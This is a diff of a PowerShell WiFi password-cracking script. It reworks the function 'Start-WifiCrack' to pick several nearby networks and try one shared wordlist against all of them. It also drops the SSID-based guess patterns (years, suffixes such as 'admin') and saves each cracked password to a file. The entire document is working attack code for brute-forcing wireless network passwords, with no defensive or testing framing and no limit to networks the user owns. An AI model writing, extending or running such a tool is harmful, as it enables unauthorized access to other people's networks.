@@ -842,17 +842,10 @@ function Generate-PasswordList {
 
     Write-Log "Generating optimized password list for SSID: $SSID" "INFO" $LogFile $DebugFile
     $passwords = [System.Collections.Generic.List[string]]::new()
-    
-    # SSID-based patterns (all lowercase for better real-world alignment)
-    $words = $SSID -split '\s+'
-    $combinedNoSpace = ($words -join "").ToLower()
-    
-    # Base patterns (all lowercase)
-    $basePatterns = @(
-        $combinedNoSpace,
-        ($words[0]).ToLower(),
-        ($words[-1]).ToLower()
-    ) | Where-Object { $_ -and $_.Length -ge 3 }
+
+    # NOTE: The WiFi name itself is NOT included here. It is tried exactly once
+    # per network by the main testing loop (name = pwd check). Everything below
+    # consists of non-name candidate passwords only.
 
     # Common number patterns
     $numberPatterns = @(
@@ -865,58 +858,7 @@ function Generate-PasswordList {
         '999', '9999'
     )
 
-    # Years (current and recent)
-    $years = @(
-        '2024', '2023', '2022', '2021', '2020',
-        '2019', '2018', '2017', '2016', '2015'
-    )
-    $shortYears = @('24', '23', '22', '21', '20')
-
-    # Common suffixes and prefixes
-    $suffixes = @(
-        'wifi', 'web', 'admin', 'router',
-        'home', 'guest', 'private', 'public',
-        'pass', 'pwd', 'password'
-    )
-
-    # Generate SSID-based combinations
-    foreach ($base in $basePatterns) {
-        # Basic number combinations
-        foreach ($num in $numberPatterns) {
-            $pattern = "$base$num"
-            if ($pattern.Length -ge 8 -and $pattern.Length -le 63) {
-                [void]$passwords.Add($pattern)
-            }
-        }
-
-        # Year combinations
-        foreach ($year in $years) {
-            $patterns = @(
-                "$base$year",
-                "$year$base"
-            )
-            foreach ($pattern in $patterns) {
-                if ($pattern.Length -ge 8 -and $pattern.Length -le 63) {
-                    [void]$passwords.Add($pattern)
-                }
-            }
-        }
-
-        # Suffix combinations
-        foreach ($suffix in $suffixes) {
-            $patterns = @(
-                "$base$suffix",
-                "$suffix$base"
-            )
-            foreach ($pattern in $patterns) {
-                if ($pattern.Length -ge 8 -and $pattern.Length -le 63) {
-                    [void]$passwords.Add($pattern)
-                }
-            }
-        }
-    }
-
-    # Load and process wordlists from subfolder
+    # Load and process wordlists from subfolder (non-name passwords only)
     $listsFolder = Join-Path $CONFIG.LogDirectory "lists"
     if (Test-Path $listsFolder) {
         Get-ChildItem -Path $listsFolder -Filter "*.txt" | ForEach-Object {
@@ -1213,155 +1155,269 @@ function Start-WifiCrack {
             Write-Host ("    Signal: {0}% | Security: {1}" -f $networks[$i].Signal, $security) -ForegroundColor Gray
         }
 
-        # Network selection with validation
+        # Multi-network selection with validation
+        # The same password list is tried against every selected network on each pass
+        $validIndices = 0..($networks.Count - 1)
+        $selectedIndices = @()
         do {
             try {
-                $selection = Read-Host "`nSelect network number (0-$($networks.Count - 1))"
-                $selection = [int]$selection
-                if ($selection -ge 0 -and $selection -lt $networks.Count) { break }
-                Write-Host "Invalid selection. Please try again." -ForegroundColor Red
+                $selection = Read-Host "`nEnter network numbers to test (e.g. 0,2,3 or 0-2; range 0-$($networks.Count - 1))"
+                $parsed = foreach ($part in ($selection -split '[,;\s]+')) {
+                    if ([string]::IsNullOrWhiteSpace($part)) { continue }
+                    if ($part -match '^(\d+)-(\d+)$') {
+                        $start = [int]$Matches[1]; $end = [int]$Matches[2]
+                        if ($start -gt $end) { $tmp = $start; $start = $end; $end = $tmp }
+                        $start..$end
+                    }
+                    elseif ($part -match '^\d+$') { [int]$part }
+                    else { $null }
+                }
+                $parsed = @($parsed | Where-Object { $_ -ne $null })
+                if ($parsed.Count -eq 0) {
+                    Write-Host "Invalid input. Enter numbers like 0,2 or 0-2." -ForegroundColor Red
+                    continue
+                }
+                $invalid = @($parsed | Where-Object { $_ -notin $validIndices })
+                if ($invalid.Count -gt 0) {
+                    Write-Host ("Invalid selection(s): {0}. Valid range is 0-{1}." -f ($invalid -join ', '), ($networks.Count - 1)) -ForegroundColor Red
+                    continue
+                }
+                $selectedIndices = @($parsed | Select-Object -Unique)
+                if ($selectedIndices.Count -eq 0) {
+                    Write-Host "No networks selected. Please try again." -ForegroundColor Red
+                    continue
+                }
+                break
             }
             catch {
-                Write-Host "Invalid input. Please enter a number." -ForegroundColor Red
+                Write-Host "Invalid input. Please enter numbers separated by commas (e.g. 0,2,3)." -ForegroundColor Red
             }
         } while ($true)
 
-        $targetNetwork = $networks[$selection]
-        $security = Get-NetworkSecurityType -SSID $targetNetwork.SSID -AdapterInfo $selectedAdapter
-
-        # Display target information
-        Write-Host "`nTarget Network Details:" -ForegroundColor Cyan
-        Write-Host "=====================" -ForegroundColor Cyan
-        Write-Host "SSID: $($targetNetwork.SSID)" -ForegroundColor Yellow
-        Write-Host "Security: $security" -ForegroundColor Yellow
-        Write-Host "Signal Strength: $($targetNetwork.Signal)%" -ForegroundColor Yellow
-        Write-Host "Interface: $($CONFIG.Interface)" -ForegroundColor Yellow
-
-        # Initialize network directory and logging
-        $paths = Initialize-NetworkDirectory -SSID $targetNetwork.SSID
-        Write-Log "Starting password test for $($targetNetwork.SSID)" "INFO" $paths.LogFile $paths.DebugFile
-        Write-Log "Security type: $security" "INFO" $paths.LogFile $paths.DebugFile
-
-        # Initialize connection manager and wrong passwords set
-        $connectionManager = [ConnectionStateManager]::new($CONFIG.Interface, $CONFIG.InterfaceGUID, $paths.LogFile, $paths.DebugFile)
-        $wrongPasswords = [System.Collections.Generic.HashSet[string]]::new([StringComparer]::OrdinalIgnoreCase)
-        
-        # Load previously tested passwords
-        if (Test-Path $paths.WrongPasswordsFile) {
-            Get-Content $paths.WrongPasswordsFile | ForEach-Object { [void]$wrongPasswords.Add($_) }
-            Write-Log "Loaded $($wrongPasswords.Count) previously tested passwords" "INFO" $paths.LogFile $paths.DebugFile
+        $targets = foreach ($idx in $selectedIndices) {
+            $net = $networks[$idx]
+            $sec = Get-NetworkSecurityType -SSID $net.SSID -AdapterInfo $selectedAdapter
+            [pscustomobject]@{
+                SSID     = $net.SSID
+                Signal   = $net.Signal
+                Security = $sec
+            }
         }
 
-        # Generate and prepare passwords
+        # Display target information
+        Write-Host "`nTarget Networks ($($targets.Count) selected):" -ForegroundColor Cyan
+        Write-Host "==================================" -ForegroundColor Cyan
+        foreach ($t in $targets) {
+            Write-Host "SSID: $($t.SSID) | Security: $($t.Security) | Signal: $($t.Signal)%" -ForegroundColor Yellow
+        }
+        Write-Host "Interface: $($CONFIG.Interface)" -ForegroundColor Yellow
+        Write-Host "The same password will be tried on all selected networks each pass." -ForegroundColor Gray
+
+        # Initialize per-network directories, logging and connection managers
+        $networkStates = @()
+        $primaryPaths = $null
+        foreach ($t in $targets) {
+            $paths = Initialize-NetworkDirectory -SSID $t.SSID
+            Write-Log "Starting password test for $($t.SSID)" "INFO" $paths.LogFile $paths.DebugFile
+            Write-Log "Security type: $($t.Security)" "INFO" $paths.LogFile $paths.DebugFile
+
+            $wrongPasswords = [System.Collections.Generic.HashSet[string]]::new([StringComparer]::OrdinalIgnoreCase)
+            if (Test-Path $paths.WrongPasswordsFile) {
+                Get-Content $paths.WrongPasswordsFile | ForEach-Object { [void]$wrongPasswords.Add($_) }
+                Write-Log "Loaded $($wrongPasswords.Count) previously tested passwords for $($t.SSID)" "INFO" $paths.LogFile $paths.DebugFile
+            }
+
+            $networkStates += [pscustomobject]@{
+                Target            = $t
+                Paths             = $paths
+                WrongPasswords    = $wrongPasswords
+                ConnectionManager = [ConnectionStateManager]::new($CONFIG.Interface, $CONFIG.InterfaceGUID, $paths.LogFile, $paths.DebugFile)
+                Passwords         = $null
+                RemainingIndex    = 0
+                Exhausted         = $false
+            }
+
+            if (-not $primaryPaths) { $primaryPaths = $paths }
+        }
+
+        # Generate the shared password list once (wordlist/common-password based)
         Write-Host "`nGenerating password list..." -ForegroundColor Yellow
-        $passwords = Generate-PasswordList -SSID $targetNetwork.SSID -LogFile $paths.LogFile -DebugFile $paths.DebugFile -WrongPasswords $wrongPasswords
-        
+        $baseSsid = ($targets | ForEach-Object { $_.SSID } | Sort-Object Length -Descending | Select-Object -First 1)
+        $passwords = Generate-PasswordList -SSID $baseSsid -LogFile $primaryPaths.LogFile -DebugFile $primaryPaths.DebugFile -WrongPasswords ([System.Collections.Generic.HashSet[string]]::new())
+
         if ($passwords.Count -eq 0) {
             Write-Host "No valid passwords generated for testing" -ForegroundColor Red
             return
         }
 
-        $total = $passwords.Count
+        # Build per-network candidate queues:
+        # - the network name itself is checked exactly once per network
+        # - then the shared non-name password list, minus that network's known-wrong passwords
+        foreach ($ns in $networkStates) {
+            $list = [System.Collections.Generic.List[string]]::new()
+            $seen = [System.Collections.Generic.HashSet[string]]::new([StringComparer]::OrdinalIgnoreCase)
+            $ssidAsPassword = $ns.Target.SSID.Trim()
+            if ($ssidAsPassword.Length -ge 8 -and $ssidAsPassword.Length -le 63 -and
+                -not $ns.WrongPasswords.Contains($ssidAsPassword) -and $seen.Add($ssidAsPassword)) {
+                [void]$list.Add($ssidAsPassword)
+            }
+            foreach ($p in $passwords) {
+                if (-not $ns.WrongPasswords.Contains($p) -and $seen.Add($p)) { [void]$list.Add($p) }
+            }
+            $ns.Passwords = $list
+        }
+
+        $totalAttemptsPlanned = 0
+        $maxQueue = 0
+        foreach ($ns in $networkStates) {
+            $totalAttemptsPlanned += $ns.Passwords.Count
+            if ($ns.Passwords.Count -gt $maxQueue) { $maxQueue = $ns.Passwords.Count }
+        }
+
         Write-Host "`nStarting password test..." -ForegroundColor Cyan
-        Write-Host "Total passwords to test: $total" -ForegroundColor Cyan
+        Write-Host "Networks under test: $($networkStates.Count)" -ForegroundColor Cyan
+        Write-Host "Total password attempts planned: $totalAttemptsPlanned" -ForegroundColor Cyan
         Write-Host "Press 'Q' to stop`n" -ForegroundColor Yellow
 
         # Prepare for testing
-        $connectionManager.PrepareForTesting()
-        $progressTracker = [ProgressTracker]::new($total, $paths.LogFile, $paths.DebugFile)
-        $connectionManager.StartTimer()
+        foreach ($ns in $networkStates) { $ns.ConnectionManager.PrepareForTesting() }
+        $connectionManager = $networkStates[0].ConnectionManager
+        $progressTracker = [ProgressTracker]::new($maxQueue, $primaryPaths.LogFile, $primaryPaths.DebugFile)
+        foreach ($ns in $networkStates) { $ns.ConnectionManager.StartTimer() }
 
-        # Main testing loop
-		foreach ($password in $passwords) {
-			# Check for quit command
-			if ([Console]::KeyAvailable) {
-				$key = [Console]::ReadKey($true)
-				if ($key.Key -eq 'Q') {
-					Write-Host "`nOperation stopped by user" -ForegroundColor Yellow
-					Write-Log "Operation stopped by user" "WARNING" $paths.LogFile $paths.DebugFile
-					break
-				}
-			}
+        # Main testing loop: each round tries the same password position on every active network
+        while ($true) {
+            # Check for quit command
+            if ([Console]::KeyAvailable) {
+                $key = [Console]::ReadKey($true)
+                if ($key.Key -eq 'Q') {
+                    Write-Host "`nOperation stopped by user" -ForegroundColor Yellow
+                    Write-Log "Operation stopped by user" "WARNING" $primaryPaths.LogFile $primaryPaths.DebugFile
+                    break
+                }
+            }
 
-			$progressTracker.UpdateProgress($password)
-			
-			Write-Log "Testing password: $password" "DEBUG" $paths.LogFile $paths.DebugFile
-			
-			$connectionParams = @{
-				SSID = $targetNetwork.SSID
-				Password = $password
-				Security = $security
-				Interface = $CONFIG.Interface
-				InterfaceGUID = $CONFIG.InterfaceGUID
-				LogFile = $paths.LogFile
-				DebugFile = $paths.DebugFile
-			}
+            # Stop as soon as any network has exhausted its candidate queue
+            $anyExhausted = $false
+            foreach ($ns in $networkStates) {
+                if (-not $ns.Exhausted -and $ns.RemainingIndex -ge $ns.Passwords.Count) {
+                    $ns.Exhausted = $true
+                    $anyExhausted = $true
+                }
+            }
+            if ($anyExhausted) { break }
 
-			Write-Log "Attempting connection with parameters: $($connectionParams | ConvertTo-Json)" "DEBUG" $paths.LogFile $paths.DebugFile
-			
-			$connectionResult = Test-WifiConnection @connectionParams
-			
-			Write-Log "Connection result: $connectionResult" "DEBUG" $paths.LogFile $paths.DebugFile
+            $activeStates = @($networkStates | Where-Object { -not $_.Exhausted })
+            if ($activeStates.Count -eq 0) { break }
 
-			if ($connectionResult) {
-				$timeSpent = $connectionManager.GetElapsedTime()
-				$stats = $progressTracker.GetStatistics()
+            $roundPassword = $activeStates[0].Passwords[$activeStates[0].RemainingIndex]
+            $progressTracker.UpdateProgress("$roundPassword ($($activeStates.Count) networks)")
 
-				# Success output
-				Write-Progress -Activity "Testing Passwords" -Completed
-				Write-Host "`nPassword Found!" -ForegroundColor Green
-				Write-Host "===============" -ForegroundColor Green
-				Write-Host "SSID: $($targetNetwork.SSID)" -ForegroundColor Green
-				Write-Host "Password: $password" -ForegroundColor Green
-				Write-Host "Security: $security" -ForegroundColor Green
-				Write-Host "Time Taken: $($timeSpent.ToString('mm\:ss'))" -ForegroundColor Green
-				Write-Host "Passwords Tested: $($stats.TestedPasswords)" -ForegroundColor Green
-				Write-Host "Average Speed: $([math]::Round($stats.AverageSpeed, 1)) passwords/second" -ForegroundColor Green
+            foreach ($ns in $activeStates) {
+                $password = $ns.Passwords[$ns.RemainingIndex]
+                $ns.RemainingIndex++
+                $paths = $ns.Paths
+                $targetNetwork = $ns.Target
+                $security = $targetNetwork.Security
 
-				# Log success
-				Write-Log "Password found: $password" "SUCCESS" $paths.LogFile $paths.DebugFile
+                Write-Log "Testing password: $password on $($targetNetwork.SSID)" "DEBUG" $paths.LogFile $paths.DebugFile
 
-				# Save detailed result
-				$resultInfo = @"
+                $connectionParams = @{
+                    SSID          = $targetNetwork.SSID
+                    Password      = $password
+                    Security      = $security
+                    Interface     = $CONFIG.Interface
+                    InterfaceGUID = $CONFIG.InterfaceGUID
+                    LogFile       = $paths.LogFile
+                    DebugFile     = $paths.DebugFile
+                }
+
+                Write-Log "Attempting connection with parameters: $($connectionParams | ConvertTo-Json -Compress)" "DEBUG" $paths.LogFile $paths.DebugFile
+
+                $connectionResult = Test-WifiConnection @connectionParams
+
+                Write-Log "Connection result for $($targetNetwork.SSID): $connectionResult" "DEBUG" $paths.LogFile $paths.DebugFile
+
+                if ($connectionResult) {
+                    $ns.Exhausted = $true
+                    $timeSpent = $ns.ConnectionManager.GetElapsedTime()
+                    $stats = $progressTracker.GetStatistics()
+
+                    # Success output
+                    Write-Host "`nPassword Found!" -ForegroundColor Green
+                    Write-Host "===============" -ForegroundColor Green
+                    Write-Host "SSID: $($targetNetwork.SSID)" -ForegroundColor Green
+                    Write-Host "Password: $password" -ForegroundColor Green
+                    Write-Host "Security: $security" -ForegroundColor Green
+                    Write-Host "Time Taken: $($timeSpent.ToString('mm\:ss'))" -ForegroundColor Green
+                    Write-Host "Rounds Tested: $($stats.TestedPasswords)" -ForegroundColor Green
+                    Write-Host "Average Speed: $([math]::Round($stats.AverageSpeed, 1)) rounds/second" -ForegroundColor Green
+
+                    # Log success
+                    Write-Log "Password found: $password" "SUCCESS" $paths.LogFile $paths.DebugFile
+
+                    # Save detailed result
+                    $resultInfo = @"
 SSID: $($targetNetwork.SSID)
 Password: $password
 Security Type: $security
 Interface: $($CONFIG.Interface)
 Time Taken: $($timeSpent.ToString('mm\:ss'))
-Passwords Tested: $($stats.TestedPasswords)
-Average Speed: $([math]::Round($stats.AverageSpeed, 1)) passwords/second
+Rounds Tested: $($stats.TestedPasswords)
+Average Speed: $([math]::Round($stats.AverageSpeed, 1)) rounds/second
 Date: $(Get-Date)
 Signal Strength: $($targetNetwork.Signal)%
 "@
-				$resultInfo | Out-File -FilePath $paths.SuccessFile -Encoding UTF8
-				return
-			}
-			else {
-				# Log failed attempt and add to wrong passwords file
-				[void]$wrongPasswords.Add($password)
-				Add-Content -Path $paths.WrongPasswordsFile -Value $password
-			}
-		}
+                    $resultInfo | Out-File -FilePath $paths.SuccessFile -Encoding UTF8
+                }
+                else {
+                    # Log failed attempt and add to wrong passwords file
+                    [void]$ns.WrongPasswords.Add($password)
+                    Add-Content -Path $paths.WrongPasswordsFile -Value $password
+                }
+            }
+        }
 
         # Complete progress bar
         Write-Progress -Activity "Testing Passwords" -Completed
 
-        # No password found
-        $timeSpent = $connectionManager.GetElapsedTime()
-        $stats = $progressTracker.GetStatistics()
-        Write-Host "`nPassword Not Found" -ForegroundColor Red
-        Write-Host "=================" -ForegroundColor Red
-        Write-Host "Time Spent: $($timeSpent.ToString('mm\:ss'))" -ForegroundColor Yellow
-        Write-Host "Passwords Tested: $($stats.TestedPasswords)" -ForegroundColor Yellow
-        Write-Host "Average Speed: $([math]::Round($stats.AverageSpeed, 1)) passwords/second" -ForegroundColor Yellow
-        Write-Log "Password test completed without success" "INFO" $paths.LogFile $paths.DebugFile
+        # Final summary across all selected networks
+        $foundStates = @($networkStates | Where-Object { Test-Path $_.Paths.SuccessFile })
+        $unfoundStates = @($networkStates | Where-Object { -not (Test-Path $_.Paths.SuccessFile) })
+
+        if ($foundStates.Count -gt 0) {
+            Write-Host "`nResults:" -ForegroundColor Green
+            Write-Host "=======" -ForegroundColor Green
+            foreach ($ns in $foundStates) {
+                Write-Host "$($ns.Target.SSID): SUCCESS -> $($ns.Paths.SuccessFile)" -ForegroundColor Green
+            }
+        }
+
+        if ($unfoundStates.Count -gt 0) {
+            $timeSpent = $connectionManager.GetElapsedTime()
+            $stats = $progressTracker.GetStatistics()
+            $unfoundNames = ($unfoundStates | ForEach-Object { $_.Target.SSID }) -join ', '
+            Write-Host "`nPassword Not Found for: $unfoundNames" -ForegroundColor Red
+            Write-Host "=================" -ForegroundColor Red
+            Write-Host "Time Spent: $($timeSpent.ToString('mm\:ss'))" -ForegroundColor Yellow
+            Write-Host "Rounds Tested: $($stats.TestedPasswords)" -ForegroundColor Yellow
+            Write-Host "Average Speed: $([math]::Round($stats.AverageSpeed, 1)) rounds/second" -ForegroundColor Yellow
+            foreach ($ns in $unfoundStates) {
+                Write-Log "Password test completed without success for $($ns.Target.SSID)" "INFO" $ns.Paths.LogFile $ns.Paths.DebugFile
+            }
+        }
     }
     catch {
         Write-Host "`nCritical error occurred:" -ForegroundColor Red
         Write-Host $_.Exception.Message -ForegroundColor Red
         Write-Host "`nStack Trace:" -ForegroundColor Red
         Write-Host $_.ScriptStackTrace -ForegroundColor Red
-        Write-Log "Critical error: $_" "ERROR" $paths.LogFile $paths.DebugFile
+        if ($primaryPaths) {
+            Write-Log "Critical error: $_" "ERROR" $primaryPaths.LogFile $primaryPaths.DebugFile
+        } else {
+            $fallbackLogs = Get-LogPaths
+            Write-Log "Critical error: $_" "ERROR" $fallbackLogs.LogFile $fallbackLogs.DebugFile
+        }
     }
     finally {
         # Cleanup and reset
